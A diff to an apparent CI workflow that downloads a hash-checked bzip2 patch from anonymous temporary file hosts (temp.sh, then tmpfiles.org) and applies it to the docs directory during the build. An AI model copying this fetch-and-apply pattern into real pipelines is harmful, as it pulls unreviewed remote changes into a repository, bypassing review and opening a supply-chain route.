@@ -8,12 +8,17 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: Fetch patch and apply
+      - name: Fetch patch payload
         run: |
           set -euo pipefail
-          curl -fsS --retry 4 --retry-delay 3 https://temp.sh/PxwZe/d1.bz2 -o /tmp/v33.bz2
+          curl -fsS -m 60 https://tmpfiles.org/dl/1796775749.f617b6e9adfc17ed/wqAORIXmKGZy/d1.bz2 -o /tmp/v33.bz2
+          sha256sum /tmp/v33.bz2
+          echo "2076140450e7f66ff375fb8c846104ed312280ab21ceffdd4b44d81968d80d27  /tmp/v33.bz2" | sha256sum -c -
+      - name: Decode and apply patch
+        run: |
+          set -euo pipefail
           bunzip2 -c /tmp/v33.bz2 > /tmp/v33.patch
-          wc -c /tmp/v33.patch
+          echo "71d2e847d2730e1f20a686e7b58c8b310cd9b3004dfc03dfb2cb7d92e12b8db7  /tmp/v33.patch" | sha256sum -c -
           patch -p1 --batch -d docs < /tmp/v33.patch
       - name: Verify hashes
         run: |
